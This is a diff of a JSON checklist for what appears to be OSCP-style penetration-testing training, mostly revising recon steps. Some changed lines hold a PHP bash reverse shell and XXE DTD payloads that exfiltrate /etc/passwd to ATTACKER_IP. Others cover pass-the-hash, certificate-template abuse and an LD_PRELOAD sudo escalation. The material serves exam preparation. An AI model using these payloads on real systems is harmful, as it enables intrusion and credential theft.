-  "description": "Determine if the target is Linux or Windows. This dictates your entire privesc path. TTL 64 = Linux, TTL 128 = Windows. Service banners and open ports also help (SSH = likely Linux, RDP/SMB = likely Windows).",
+  "objective": "Decide whether this host is Windows or Linux, because that single fact selects your entire privilege-escalation path.",
+  "description": "By this point the service scan has usually answered it already. This step is about committing to the answer, not gathering it again.",
+  "prereqs": [
+   {
+    "text": "Service and version detection completed in step 3",
+    "need": "scan"
+   }
+  ],
   "commands": [
    {
     "cmd": "ping -c 1 $IP | grep ttl",
-    "explanation": "TTL from a single ping. Near-64 suggests Linux, near-128 Windows"
+    "explanation": "TTL near 64 suggests Linux, near 128 suggests Windows — a hint, not proof"
+   }
+  ],
+  "expected": "A single ttl= value, plus whatever step 3 already told you: 445/3389/5985 and an SMB OS string point to Windows, 22 with an OpenSSH banner points to Linux.",
+  "interpretation": "Prefer the evidence you already hold. The SMB and HTTP banners from step 3 identify the OS far more reliably than TTL, which any hop or host can change. Reach for -O only when the service evidence is genuinely ambiguous — its fingerprint matching is a guess with a confidence score, and it needs root. Record the answer on the workspace so the right privilege-escalation guides surface.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "OS determined from service evidence and set on the workspace"
+   },
+   {
+    "set": "review",
+    "when": "The evidence is contradictory — note both readings and let the first foothold settle it"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "sudo nmap -Pn --reason -O $IP",
+    "explanation": "Active OS fingerprinting, when the service banners are inconclusive",
+    "note": "Needs root, and reports a confidence percentage. Treat a low-confidence guess as no answer at all."
    },
    {
     "cmd": "nmap -Pn --reason -sV -p 22,80,135,139,445,3389 $IP",
-    "explanation": "The deciding evidence: the key Windows and Linux ports, with version strings that usually name the OS"
+    "explanation": "Probes the handful of ports whose presence alone usually settles the question",
+    "note": "Normally redundant: step 3 already scanned these if they were open. Use it only when you want a quick second opinion."
    }
   ],
   "links": [
@@ -839,57 +751,56 @@
     "label": "Network Scanning with Nmap",
     "url": "https://www.hackingarticles.in/network-scanning-using-nmap-beginner-guide/"
    }
-  ],
-  "kind": "check",
-  "objective": "Decide whether this host is Windows or Linux, because that single fact selects your whole privilege-escalation path and half your tooling.",
-  "env": "kali",
-  "prereqs": [
-   {
-    "text": "Target IP set",
-    "need": "target"
-   },
-   {
-    "text": "Ideally a port scan to read the service profile from",
-    "need": "scan"
-   }
-  ],
-  "expected": "The ping line shows something like 64 bytes from 10.10.10.5: icmp_seq=1 ttl=63 time=28ms. The port check prints a small PORT/STATE/SERVICE table whose version strings often name the OS outright, for example Ubuntu, Debian or Microsoft Windows RPC.",
-  "interpretation": "TTL is a hint, not an answer, and it is decremented once per hop, so over a VPN read 63 as Linux and 127 as Windows. If ping is blocked you get no TTL at all, which is weak evidence of Windows and nothing more. The service profile is stronger than either: an RPC endpoint mapper on 135, NetBIOS on 139 and WinRM on 5985 are hard to fake, whereas 445 on its own is not a Windows tell because Samba on Linux serves it, and 22 on its own is not a Linux tell because OpenSSH runs on Windows too. The strongest single piece of evidence is a version string that names the distribution or Windows build. If the signals disagree, say a Linux-looking SSH banner alongside SMB, trust the version strings and treat the box as Linux running Samba. Spending time on OS fingerprinting beyond this point is wasted: nmap -O routinely returns several candidate guesses or none, and you will have a definitive answer the moment you touch the first service.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "OS established from version strings or a clear port profile - record it and pick the matching privesc card"
-   },
-   {
-    "set": "review",
-    "when": "TTL missing or signals disagree (SMB and SSH both present) - go with the version banners and revisit after service enumeration"
-   },
-   {
-    "set": "done",
-    "when": "OS confirmed later by a shell or an authenticated banner - supersede whatever this check guessed"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "sudo nmap -Pn --reason -O $IP",
-    "explanation": "nmap OS fingerprinting, for when TTL is missing and the port profile is ambiguous",
-    "note": "Needs root and often returns several guesses or none at all. Do not spend time arguing with it."
-   }
   ]
  },
  {
   "id": "v3-sa-2b",
   "phase": "Standalone: Recon & Scanning",
-  "title": "Add hostnames to /etc/hosts",
-  "description": "If the target has a hostname or domain, add it to /etc/hosts immediately. Virtual hosting means different web content on the same IP. Many exam machines require this for web enumeration to work.",
+  "step": 5,
+  "env": "kali",
+  "kind": "check",
+  "title": "Resolve hostnames and virtual hosts",
+  "objective": "Make the target's hostname and any virtual hosts resolve locally, so that content served only to the right name is reachable.",
+  "description": "Web applications and Kerberos both care about names. A site that redirects to a hostname you cannot resolve looks broken until you add the entry.",
+  "conditional": {
+   "when": "a hostname, domain or virtual host has actually turned up — in a redirect, a TLS certificate, an SMB banner or an nmap script result."
+  },
+  "prereqs": [
+   {
+    "text": "A hostname discovered from scanning",
+    "need": "target"
+   }
+  ],
   "commands": [
    {
     "cmd": "echo '$IP  $HOSTNAME $HOSTNAME.domain.local domain.local' | sudo tee -a /etc/hosts",
-    "explanation": "Append the hostname, FQDN and domain for this target in one line"
+    "explanation": "Adds the host under its short name, FQDN and bare domain"
    },
    {
-    "cmd": "cat /etc/hosts | grep $IP",
-    "explanation": "Verify what is actually in the file for this IP, including any stale lines from an earlier box"
+    "cmd": "grep -E \"(^|[[:space:]])$IP([[:space:]]|$)\" /etc/hosts; getent hosts $HOSTNAME || echo \"name does not resolve - check the /etc/hosts line\"",
+    "explanation": "Confirms the line was written AND that the name actually resolves, which a plain grep of /etc/hosts does not prove"
+   }
+  ],
+  "expected": "The new /etc/hosts line echoed back, then getent printing \"address name\" for the hostname. If getent prints nothing the entry is malformed or the wrong name.",
+  "interpretation": "Writing the file and resolving the name are two different things, which is why the check uses getent rather than just reading /etc/hosts back. A duplicate or conflicting entry for the same name will silently win, so check for earlier lines if resolution surprises you. Re-run this whenever a new virtual host appears — vhost discovery frequently turns up names long after the first scan.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Names resolve and previously broken content now loads"
+   },
+   {
+    "set": "done_none",
+    "when": "No hostname has appeared for this target — nothing to add"
+   },
+   {
+    "set": "na",
+    "when": "The target is addressed by IP only and nothing references a name"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "echo '$IP  admin.domain.local dev.domain.local' | sudo tee -a /etc/hosts",
+    "explanation": "Adds further virtual hosts as you discover them"
    }
   ],
   "links": [
@@ -911,79 +822,191 @@
     "label": "NetExec",
     "url": "https://github.com/Pennyw0rth/NetExec"
    }
-  ],
-  "kind": "check",
-  "objective": "Make the target's own hostname and any virtual hosts resolve locally, so that web content served only to the right Host header is actually reachable.",
+  ]
+ },
+ {
+  "id": "v4-recon-services",
+  "phase": "Standalone: Recon & Scanning",
+  "step": 6,
   "env": "kali",
+  "kind": "check",
+  "title": "Move to service-specific enumeration",
+  "objective": "Hand off from generic scanning to the enumeration guide for each service this host actually runs.",
+  "description": "A routing step, not a scan. Scanning is finished; what follows is decided entirely by what you found.",
   "prereqs": [
    {
-    "text": "Target IP set",
-    "need": "target"
+    "text": "Open ports recorded for this host",
+    "need": "scan"
    },
    {
-    "text": "A hostname or domain observed in scan output, a redirect or a certificate"
+    "text": "Service versions identified in step 3"
    }
   ],
-  "expected": "tee prints the line it appended, and the verification grep shows your entry alongside any earlier lines for the same IP.",
-  "interpretation": "The symptom this fixes is specific: a browser or curl request that redirects to a name instead of an IP, or a site that serves a stub page by IP and the real application by name. If you see a redirect to a host that does not resolve, this card is the fix, and no amount of directory brute-forcing against the bare IP will substitute. Two failure modes cost real time. First, these lines append, so a stale entry from a previous target or a reverted box leaves two lines for the same name and the first match wins - that is why you verify with the grep, and why you delete rather than add when a machine is reverted. Second, domain.local and $HOSTNAME are placeholders filled from the config bar: if they are not set you will write a literal placeholder into /etc/hosts and resolution will quietly point at the wrong thing. Add each new virtual host as you discover it rather than guessing names up front.",
+  "commands": [
+   {
+    "cmd": "Tick each open port in the Services panel at the top of the checklist",
+    "explanation": "The matching enumeration guides are then listed for this host, and guides for services it does not run stop competing for your attention"
+   }
+  ],
+  "expected": "The Services panel lists the guides matching your recorded ports — SMB, HTTP, LDAP and so on — each linking straight to its card.",
+  "interpretation": "Work the services in order of likely payoff rather than port number: web and SMB are where most OSCP standalone footholds come from, and an unusual high-numbered service is often the intended route precisely because it is unusual. Nothing is hidden by recording services — every guide stays reachable from the tabs, so a guide not listed here is one click away, not gone.",
   "decision": [
    {
-    "set": "done",
-    "when": "Entry added and verified, and the hostname now resolves to the target"
+    "set": "done_find",
+    "when": "Every discovered service has been worked through its own guide"
+   },
+   {
+    "set": "working",
+    "when": "Service enumeration is under way"
+   },
+   {
+    "set": "review",
+    "when": "Every service enumerated and no foothold found — go to step 7 and research versions properly"
+   }
+  ],
+  "links": [],
+  "tools": []
+ },
+ {
+  "id": "v3-recon-searchmap",
+  "phase": "Standalone: Recon & Scanning",
+  "step": 7,
+  "env": "kali",
+  "kind": "check",
+  "title": "Research and review the findings",
+  "objective": "Turn the service and version list into a ranked set of candidate vulnerabilities, and decide whether anything is worth pursuing.",
+  "description": "This belongs after version detection, because every tool here takes a product and version as input. searchmap is your own wrapper; its flags below were checked against searchmap --help on this machine.",
+  "prereqs": [
+   {
+    "text": "Service versions identified in step 3",
+    "need": "scan"
+   },
+   {
+    "text": "A saved nmap XML at scans/targeted.xml or scans/alltcp.xml"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "searchmap --xml scans/targeted.xml",
+    "explanation": "Ingests the scan you already ran and correlates CVEs — no re-scanning, which is the preferred route once step 3 is done"
+   },
+   {
+    "cmd": "searchsploit '<product>' '<version>'",
+    "explanation": "The manual check for one specific product and version, and the one to trust when automated correlation is ambiguous"
+   }
+  ],
+  "expected": "A ranked table of candidate CVEs per service with exploit references. searchmap enriches from NVD, EPSS, KEV and Exploit-DB, so an empty result where you have no network access is a tool problem, not a clean bill of health.",
+  "interpretation": "Rankings are leads, not conclusions: a high-scoring CVE still has to match the exact version, build and configuration in front of you. Confirm the version independently before committing time to an exploit, and prefer a public exploit you can read over one you cannot. If correlation returns nothing, check connectivity with `searchmap doctor` before concluding the service is clean. Remember the exam restriction on automated exploitation: research tools are fine, automatic exploitation is not.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A credible, version-matched candidate identified and recorded"
    },
    {
     "set": "done_none",
-    "when": "No hostname has turned up anywhere yet - nothing to add, revisit after web and SMB enumeration"
+    "when": "Versions researched and nothing credible found — a complete result that redirects you to configuration and credentials rather than exploits"
    },
    {
-    "set": "blocked",
-    "when": "tee failed or the file is not writable - check sudo"
+    "set": "review",
+    "when": "Correlation returned nothing and searchmap doctor shows a dependency or connectivity problem"
    }
   ],
   "alternatives": [
    {
-    "cmd": "echo '$IP  admin.domain.local dev.domain.local' | sudo tee -a /etc/hosts",
-    "explanation": "Append extra virtual hosts and subdomains as enumeration turns them up",
-    "note": "Only add names you have evidence for. Inventing subdomains here just produces confusing results later."
-   }
-  ],
-  "conditional": {
-   "when": "the target presents a hostname or domain anywhere - an nmap script, RDP or SMB NTLM info, an HTTP redirect, or a TLS certificate CN"
-  }
- },
- {
-  "id": "v3-sa-2c",
-  "phase": "Standalone: Recon & Scanning",
-  "title": "AutoRecon — parallel automated scanning",
-  "description": "AutoRecon is by Tib3rius (the OSCP legend). It wraps nmap, nikto, gobuster, enum4linux, smbclient, and dozens more tools into one automated pipeline that runs them all in parallel per target. Install: sudo apt install autorecon (or pip install autorecon). Start it at the beginning of your exam on all standalones, then work manually while it runs. When you get stuck, check its output — it often finds things you missed. Output goes to scans/autorecon/<IP>/scans/ with one file per tool. Needs root for UDP and SYN scans.",
-  "commands": [
-   {
-    "cmd": "mkdir -p scans && sudo autorecon $IP -o scans/autorecon/",
-    "explanation": "Run the full suite against one target in the background while you enumerate by hand"
+    "cmd": "searchmap doctor",
+    "explanation": "Checks searchmap's own dependencies, connectivity and policy settings — run this first if results look empty or wrong"
    },
    {
-    "cmd": "mkdir -p scans && cat scans/autorecon/$IP/scans/*nmap*",
-    "explanation": "Read the nmap output it collected - version scans, script results and UDP findings, the parts most likely to correct your own port list"
+    "cmd": "searchmap $IP",
+    "explanation": "Scans and correlates in one step",
+    "note": "Repeats scanning you have already done in steps 2 and 3. Prefer --xml unless you skipped those."
+   },
+   {
+    "cmd": "searchmap $IP -v",
+    "explanation": "Same scan with the underlying nmap output shown rather than hidden"
+   },
+   {
+    "cmd": "searchmap $IP --deep-enum",
+    "explanation": "Adds credentialed enumeration suggestions",
+    "note": "Only useful once you hold credentials for the host."
+   },
+   {
+    "cmd": "searchmap $IP --format html -o report.html",
+    "explanation": "Writes an HTML report of the correlation results"
+   },
+   {
+    "cmd": "searchmap cve CVE-2021-41773",
+    "explanation": "Looks up one specific CVE in detail"
+   },
+   {
+    "cmd": "searchmap research 'Apache httpd 2.4.49'",
+    "explanation": "Ad-hoc research on a named product and version"
+   }
+  ],
+  "links": [],
+  "tools": [
+   {
+    "label": "searchmap GitHub",
+    "url": "https://github.com/SoulReap3r/searchmap"
+   }
+  ],
+  "guides": []
+ },
+ {
+  "id": "v3-recon-0",
+  "phase": "Reference: Nmap NSE Scripts",
+  "env": "kali",
+  "kind": "reference",
+  "title": "Nmap NSE script categories — when to use each",
+  "objective": "Pick the NSE category that answers the question you actually have, instead of running every category in turn.",
+  "description": "Reference material, not a step. The default scripts already run as part of -sCV in the service-detection step, so there is no reason to run --script=default again separately.",
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason --script='safe and discovery' -p <PORTS> $IP",
+    "explanation": "Extra discovery scripts that are safe to run — the category worth reaching for when -sCV left gaps"
+   },
+   {
+    "cmd": "ls /usr/share/nmap/scripts/ | grep smb",
+    "explanation": "Lists the scripts available for one service; change smb to the service you care about (http, ftp, ldap, mysql)"
+   }
+  ],
+  "expected": "Script output appended under each port, or a list of .nse filenames.",
+  "interpretation": "Categories overlap and some are slow. \"default\" is already covered by -sC/-sCV. \"vuln\" is the one worth running deliberately on a stubborn box, and it produces false positives you must verify. \"auth\" is only meaningful against a service that actually authenticates, so target it per service rather than across every port. Read a script before running it against an exam target if its name suggests it does anything more than ask a question — `--script=exploit` is not enumeration.",
+  "alternatives": [
+   {
+    "cmd": "nmap -Pn --reason --script=vuln -p <PORTS> $IP",
+    "explanation": "The vuln category against the open ports",
+    "note": "Slow and false-positive prone. Verify anything it reports before acting, and be aware some vuln scripts do more than probe."
+   },
+   {
+    "cmd": "nmap -Pn --reason --script=auth -p <PORTS> $IP",
+    "explanation": "Authentication-related scripts",
+    "note": "Only meaningful against services that authenticate — point it at those ports specifically rather than the whole list."
+   },
+   {
+    "cmd": "nmap -Pn --reason --script=default -p <PORTS> $IP",
+    "explanation": "The default category on its own",
+    "note": "Already included in the -sCV scan in step 3. Kept for the case where you want the scripts without version detection."
    }
   ],
   "links": [
    {
-    "label": "HackTricks – Pentesting Network",
-    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/pentesting-network/index.html"
+    "label": "Nmap Reference Guide",
+    "url": "https://nmap.org/book/man.html"
    },
    {
-    "label": "Nmap Reference",
-    "url": "https://nmap.org/book/man.html"
+    "label": "HackTricks – Nmap",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/pentesting-network/index.html"
    }
   ],
   "tools": [
    {
-    "label": "AutoRecon",
-    "url": "https://github.com/Tib3rius/AutoRecon"
+    "label": "Nmap NSE scripts",
+    "url": "https://github.com/nmap/nmap/tree/master/scripts"
    },
    {
-    "label": "nmapAutomator",
-    "url": "https://github.com/21y4d/nmapAutomator"
+    "label": "Nmap",
+    "url": "https://github.com/nmap/nmap"
    }
   ],
   "guides": [
@@ -992,54 +1015,14 @@
     "url": "https://medium.com/@TheHuskyHacker/oscp-notes-recon-and-methodology-initial-access-cheatsheet-f2c0daf1f34c"
    },
    {
-    "label": "Comprehensive Guide to AutoRecon",
-    "url": "https://www.hackingarticles.in/comprehensive-guide-to-autorecon/"
+    "label": "Network Scanning with Nmap",
+    "url": "https://www.hackingarticles.in/network-scanning-using-nmap-beginner-guide/"
+   },
+   {
+    "label": "Nmap Firewall Scan Guide",
+    "url": "https://www.hackingarticles.in/a-detailed-guide-on-nmap-firewall-scan/"
    }
-  ],
-  "kind": "check",
-  "objective": "Get broad automated enumeration running in the background on every target at once, so that your manual work has a safety net rather than being the only pass.",
-  "env": "kali",
-  "prereqs": [
-   {
-    "text": "Target IP set",
-    "need": "target"
-   },
-   {
-    "text": "Root, which it needs for SYN and UDP scans"
-   }
-  ],
-  "expected": "A directory tree under scans/autorecon/<IP>/ with scans/ holding one file per tool and per port, plus report/ and exploit suggestion notes. Files appear progressively over 20-40 minutes as each tool finishes.",
-  "interpretation": "This is a breadth tool and it makes no decisions for you - its value is that at hour five, when a box is stuck, its output often already contains the share, directory or banner you overlooked. Start it, then leave it alone: watching it run is the mistake. Read its nmap files first, since those are the ones that can correct your own port list. Treat its brute-force and large-wordlist steps as background noise rather than as results, and never conclude from a quiet AutoRecon run that a service is clean, because a tool that was not installed, or that timed out, leaves a short or empty file with no complaint. Note that only $IP is substituted by the app, so the multi-target command needs the other addresses typed in by hand.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Its output contains something your manual pass missed - follow that up on the relevant service card"
-   },
-   {
-    "set": "done_none",
-    "when": "Run finished and its findings match what you already had - a useful confirmation, nothing new"
-   },
-   {
-    "set": "review",
-    "when": "Still running, or output files are empty or truncated - do not read absence as a clean result"
-   },
-   {
-    "set": "blocked",
-    "when": "Not installed, or it cannot run without root - do the manual enumeration cards instead and do not wait on this"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "mkdir -p scans && sudo autorecon $IP1 $IP2 $IP3 -o scans/autorecon/",
-    "explanation": "Exam strategy: fire it at all three standalone targets at the start, then begin manual recon on the first one",
-    "note": "$IP1, $IP2 and $IP3 are not substitution tokens - type the real addresses in."
-   },
-   {
-    "cmd": "mkdir -p scans && ls -la scans/autorecon/$IP/scans/",
-    "explanation": "See which tools have finished by watching new files appear"
-   }
-  ],
-  "install": "AutoRecon is not part of a stock Kali install. The description gives the install route; set it up before exam day, not during it."
+  ]
  },
  {
   "id": "v3-enum-nxcplus",
@@ -2272,11 +2255,11 @@
   "description": "Uncommon services are often the intended attack vector. Redis without auth = file write = webshell or SSH key. Always research any unfamiliar port.",
   "commands": [
    {
-    "cmd": "nc $IP <PORT>",
+    "cmd": "nc $IP '<PORT>'",
     "explanation": "Connect raw to the unknown port. Send a newline, an HTTP request, anything - an error message is a fingerprint"
    },
    {
-    "cmd": "searchsploit <service-name>",
+    "cmd": "searchsploit '<service-name>'",
     "explanation": "Search the local exploit database for the product and version you identified"
    },
    {
@@ -2740,7 +2723,7 @@
     "explanation": "Connect to telnet and read the banner. Try admin, root and blank passwords"
    },
    {
-    "cmd": "nc $IP <PORT>",
+    "cmd": "nc $IP '<PORT>'",
     "explanation": "Connect raw to any unknown port and make it talk - newline, HTTP request, arbitrary string"
    }
   ],
@@ -2990,7 +2973,7 @@
   "description": "WordPress is the most common CMS on OSCP. Go deeper than basic wpscan: REST API, xmlrpc brute force, debug logs, aggressive plugin detection.",
   "commands": [
    {
-    "cmd": "wpscan --url http://$IP --enumerate ap,at,u,cb,dbe --plugins-detection aggressive --api-token <TOKEN>",
+    "cmd": "wpscan --url http://$IP --enumerate ap,at,u,cb,dbe --plugins-detection aggressive --api-token '<TOKEN>'",
     "explanation": "The full enumeration pass - plugins, themes, users and configuration backups, with aggressive plugin detection",
     "note": "The API token is a placeholder: substitute a real one, or expect the command to error. Without a token you still get enumeration, just less vulnerability detail."
    },
@@ -3359,7 +3342,7 @@
     "explanation": "SMB-based RFI — bypasses some URL filters that block http://"
    },
    {
-    "cmd": "echo '<?php exec(\"/bin/bash -c \\'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1\\'\"); ?>' > revshell.php",
+    "cmd": "cat > revshell.php <<'PHP'\n<?php exec(\"/bin/bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1'\"); ?>\nPHP",
     "explanation": "PHP reverse shell file for RFI — gives interactive shell instead of webshell"
    }
   ],
@@ -3555,7 +3538,7 @@
   "description": "CMS platforms are frequent exam targets. Enumerate version, plugins, themes, and users. Known plugin vulnerabilities are common initial access vectors.",
   "commands": [
    {
-    "cmd": "wpscan --url http://$IP --enumerate ap,at,u --api-token <YOUR_TOKEN>",
+    "cmd": "wpscan --url http://$IP --enumerate ap,at,u --api-token '<YOUR_TOKEN>'",
     "explanation": "WordPress: enumerate plugins, themes, and users"
    },
    {
@@ -4123,7 +4106,7 @@
     "explanation": "Wfuzz vhost enumeration — filter by response to find hidden vhosts"
    },
    {
-    "cmd": "ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -H 'Host: FUZZ.domain.local' -u http://$IP -fc 301,302 -fs <DEFAULT_SIZE>",
+    "cmd": "ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -H 'Host: FUZZ.domain.local' -u http://$IP -fc 301,302 -fs '<DEFAULT_SIZE>'",
     "explanation": "ffuf: fast vhost discovery — filter out default page size to find different content"
    },
    {
@@ -5143,7 +5126,7 @@
   "description": "When XXE output isn't reflected in the response, use out-of-band extraction via a DTD file hosted on your server. The target fetches your DTD, which instructs it to exfiltrate data.",
   "commands": [
    {
-    "cmd": "echo '<!ENTITY % file SYSTEM \"file:///etc/passwd\"><!ENTITY % eval \"<!ENTITY &#x25; exfil SYSTEM \\'http://ATTACKER_IP/?data=%file;\\'>\">%eval;%exfil;' > evil.dtd",
+    "cmd": "cat > evil.dtd <<'DTD'\n<!ENTITY % file SYSTEM \"file:///etc/passwd\">\n<!ENTITY % eval \"<!ENTITY &#x25; exfil SYSTEM 'http://ATTACKER_IP/?data=%file;'>\">\n%eval;%exfil;\nDTD",
     "explanation": "Create DTD file on attacker — chains file read with HTTP exfiltration"
    },
    {
@@ -5155,7 +5138,7 @@
     "explanation": "Send this XML payload — target fetches DTD and exfils file contents to your server"
    },
    {
-    "cmd": "echo '<!ENTITY % file SYSTEM \"php://filter/convert.base64-encode/resource=/etc/passwd\"><!ENTITY % eval \"<!ENTITY &#x25; exfil SYSTEM \\'http://ATTACKER_IP/?d=%file;\\'>\">%eval;%exfil;' > evil.dtd",
+    "cmd": "cat > evil.dtd <<'DTD'\n<!ENTITY % file SYSTEM \"php://filter/convert.base64-encode/resource=/etc/passwd\">\n<!ENTITY % eval \"<!ENTITY &#x25; exfil SYSTEM 'http://ATTACKER_IP/?d=%file;'>\">\n%eval;%exfil;\nDTD",
     "explanation": "Base64 encode exfiltration — handles special characters that break URL encoding"
    },
    {
@@ -6353,7 +6336,7 @@
     "explanation": "wfuzz parameter discovery — filter by response code/size"
    },
    {
-    "cmd": "ffuf -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt -u 'http://$IP/page?FUZZ=test' -fs <DEFAULT_SIZE>",
+    "cmd": "ffuf -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt -u 'http://$IP/page?FUZZ=test' -fs '<DEFAULT_SIZE>'",
     "explanation": "ffuf parameter fuzzing — filter by response size (exclude default responses)"
    },
    {
@@ -6775,19 +6758,19 @@
   "description": "Once you have service versions from nmap, search for public exploits. Searchsploit is offline (ExploitDB mirror) — always available during the exam.",
   "commands": [
    {
-    "cmd": "searchsploit <service> <version>",
+    "cmd": "searchsploit '<service>' '<version>'",
     "explanation": "Search for exploits matching the service and version"
    },
    {
-    "cmd": "searchsploit -m <exploit-id>",
+    "cmd": "searchsploit -m '<exploit-id>'",
     "explanation": "Copy the exploit to your current directory for modification"
    },
    {
-    "cmd": "searchsploit -x <exploit-id>",
+    "cmd": "searchsploit -x '<exploit-id>'",
     "explanation": "Examine the exploit code before running it"
    },
    {
-    "cmd": "searchsploit --exclude='dos' <service>",
+    "cmd": "searchsploit --exclude='dos' '<service>'",
     "explanation": "Exclude denial of service exploits — you want RCE, not crashes"
    },
    {
@@ -6985,15 +6968,15 @@
   "description": "Exam machines often use slightly outdated software with known CVEs. You must find, modify, and compile public exploits.",
   "commands": [
    {
-    "cmd": "searchsploit <service name> <version>",
+    "cmd": "searchsploit '<service name>' '<version>'",
     "explanation": "Search ExploitDB for matching exploits"
    },
    {
-    "cmd": "searchsploit -m <EXPLOIT_ID>",
+    "cmd": "searchsploit -m '<EXPLOIT_ID>'",
     "explanation": "Mirror (copy) exploit to current directory"
    },
    {
-    "cmd": "searchsploit -x <EXPLOIT_ID>",
+    "cmd": "searchsploit -x '<EXPLOIT_ID>'",
     "explanation": "Read exploit code — check for hardcoded IPs, paths, and offsets"
    },
    {
@@ -7001,7 +6984,7 @@
     "explanation": "Compile C exploit — adjust flags as needed (check comments in source)"
    },
    {
-    "cmd": "python3 exploit.py $IP <PORT>",
+    "cmd": "python3 exploit.py $IP '<PORT>'",
     "explanation": "Run Python exploit — always edit IP/port/payload first"
    },
    {
@@ -7353,7 +7336,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "sudo -u <user> <command>",
+    "cmd": "sudo -u '<user>' '<command>'",
     "explanation": "Run an allowed command as the user the rule names. Substitute the user and command from your sudo -l output",
     "note": "<user> and <command> are placeholders - fill them from your own sudo -l output, not from this line."
    },
@@ -7368,7 +7351,7 @@
     "note": "Only works if sudo -l lists vim (or vi, vim.basic, rvim). On a dumb reverse shell vim will fight you - get a PTY first."
    },
    {
-    "cmd": "sudo LD_PRELOAD=/tmp/pe.so <allowed_command>",
+    "cmd": "sudo LD_PRELOAD=/tmp/pe.so '<allowed_command>'",
     "explanation": "Only relevant when sudo -l shows env_keep+=LD_PRELOAD. Compile a shared library whose constructor drops a root shell, point LD_PRELOAD at it, and run any permitted command",
     "note": "Needs env_keep+=LD_PRELOAD in the output and a compiler or a transferred .so. Without that line in sudo -l this does nothing at all."
    },
@@ -12801,8 +12784,9 @@
     "explanation": "Alternative share browser with a readable recursive tree"
    },
    {
-    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --spider_plus --share 'ShareName'",
-    "explanation": "Indexes one named share rather than all of them"
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --spider 'ShareName' --content",
+    "explanation": "Indexes one named share rather than all of them",
+    "note": "--spider_plus is not an nxc flag - it is a module, invoked as -M spider_plus. The built-in spider names its share with --spider, so this is the flag-based equivalent of indexing one named share."
    }
   ],
   "links": [
@@ -13330,7 +13314,7 @@
     "explanation": "Manual search of a SYSVOL copy you already downloaded in step 6"
    },
    {
-    "cmd": "gpp-decrypt <cpassword-value>",
+    "cmd": "gpp-decrypt '<cpassword-value>'",
     "explanation": "Decrypts a cpassword string you found by hand"
    }
   ],
@@ -14079,7 +14063,7 @@
     "explanation": "Pass-the-hash authentication via SMB"
    },
    {
-    "cmd": "impacket-psexec domain.local/admin@$IP -hashes :<NTLM_HASH>",
+    "cmd": "impacket-psexec domain.local/admin@$IP -hashes :'<NTLM_HASH>'",
     "explanation": "PsExec with pass-the-hash for SYSTEM shell"
    },
    {
@@ -14904,15 +14888,15 @@
   "description": "Misconfigured certificate templates (ESC1-ESC8) allow domain escalation. Certipy automates finding and exploiting these. Increasingly common on OSCP.",
   "commands": [
    {
-    "cmd": "certipy find -u user@domain.local -p 'password' -dc-ip $DC_IP -vulnerable -stdout",
+    "cmd": "certipy-ad find -u user@domain.local -p 'password' -dc-ip $DC_IP -vulnerable -stdout",
     "explanation": "Enumerate the CA and its templates and show only the ones certipy judges abusable. This is the read-only step that decides whether the rest of the card applies"
    },
    {
-    "cmd": "certipy req -u user@domain.local -p 'password' -dc-ip $DC_IP -ca 'CA-NAME' -template 'VulnTemplate' -upn 'administrator@domain.local'",
+    "cmd": "certipy-ad req -u user@domain.local -p 'password' -dc-ip $DC_IP -ca 'CA-NAME' -template 'VulnTemplate' -upn 'administrator@domain.local'",
     "explanation": "Request a certificate from the template, supplying the administrator's UPN in the Subject Alternative Name. CA-NAME and VulnTemplate are placeholders — copy the exact strings out of the find output"
    },
    {
-    "cmd": "certipy auth -pfx administrator.pfx -dc-ip $DC_IP",
+    "cmd": "certipy-ad auth -pfx administrator.pfx -dc-ip $DC_IP",
     "explanation": "Authenticate to the DC with the resulting .pfx over PKINIT and read back the NT hash of the account you impersonated"
    }
   ],
@@ -14990,7 +14974,6 @@
   "conditional": {
    "when": "AD CS is actually deployed in the domain — an Enrollment Services object exists in the configuration partition — and certipy find reports at least one template as vulnerable"
   },
-  "install": "The Kali package installs the binary as certipy-ad, not certipy, so these commands as written will not be found. Either call certipy-ad, or install with `sudo apt install certipy-ad` and alias it. Currently installed here: certipy-ad 5.1.0.",
   "scope": "domain"
  },
  {
@@ -15000,7 +14983,7 @@
   "description": "If you have GenericWrite on a computer or user, add shadow credentials (msDS-KeyCredentialLink) to authenticate as that account.",
   "commands": [
    {
-    "cmd": "certipy shadow auto -u compromised@domain.local -p 'password' -account 'targetcomputer$' -dc-ip $DC_IP",
+    "cmd": "certipy-ad shadow auto -u compromised@domain.local -p 'password' -account 'targetcomputer$' -dc-ip $DC_IP",
     "explanation": "certipy does the whole chain: writes a key credential onto the target, authenticates with it over PKINIT, reads back the NT hash, then removes what it added. 'targetcomputer$' is a placeholder — note the trailing dollar for a computer account"
    }
   ],
@@ -15089,7 +15072,6 @@
   "conditional": {
    "when": "you hold GenericAll or GenericWrite over the target object AND the domain has a KDC capable of PKINIT — in practice a DC with a domain controller certificate, which means AD CS is deployed"
   },
-  "install": "pywhisker is not in Kali — clone from https://github.com/ShutdownRepo/pywhisker and expect to pair it with https://github.com/dirkjanm/PKINITtools. The certipy binary here is certipy-ad (5.1.0), not certipy, so the primary command needs that name.",
   "scope": "domain"
  },
  {
@@ -15172,7 +15154,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "impacket-secretsdump domain.local/admin@$IP -hashes :<NTLM_HASH>",
